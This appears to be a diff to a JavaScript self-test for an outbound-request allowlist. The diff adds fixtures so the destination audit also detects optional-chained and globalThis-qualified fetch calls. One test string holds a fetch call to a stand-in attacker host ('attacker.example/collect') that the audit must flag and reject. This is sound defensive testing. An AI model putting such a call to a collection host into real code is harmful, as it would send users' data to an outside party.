@@ -29,6 +29,8 @@ function isApprovedTarget(target, source, path) {
 
 const fixtures = [
   { target: '"https://api.resend.com/emails"', approved: true },
+  { target: '"https://api.resend.com/emails"', approved: true, source: 'fetch?.("https://api.resend.com/emails")' },
+  { target: '"https://api.resend.com/emails"', approved: true, source: 'globalThis.fetch("https://api.resend.com/emails")' },
   { target: '`${supabaseUrl}/auth/v1/user`', approved: true },
   { target: "api", approved: true, path: "supabase/functions/weekly-outdoor-weather/index.ts", source: 'const api = new URL("https://archive-api.open-meteo.com/v1/archive");' },
   { target: '"https://attacker.example/collect"', approved: false },
@@ -41,6 +43,9 @@ for (const fixture of fixtures) {
     "Outbound destination allowlist self-test failed for " + fixture.target
   );
 }
+const optionalFetchTargets = fetchTargets('fetch?.("https://attacker.example/collect"); globalThis.fetch("https://api.resend.com/emails")');
+assert.deepEqual(optionalFetchTargets, ['"https://attacker.example/collect"', '"https://api.resend.com/emails"'],
+  "Optional-chained and qualified fetch calls must remain visible to the destination audit.");
 
 let totalFetches = 0;
 const failures = [];
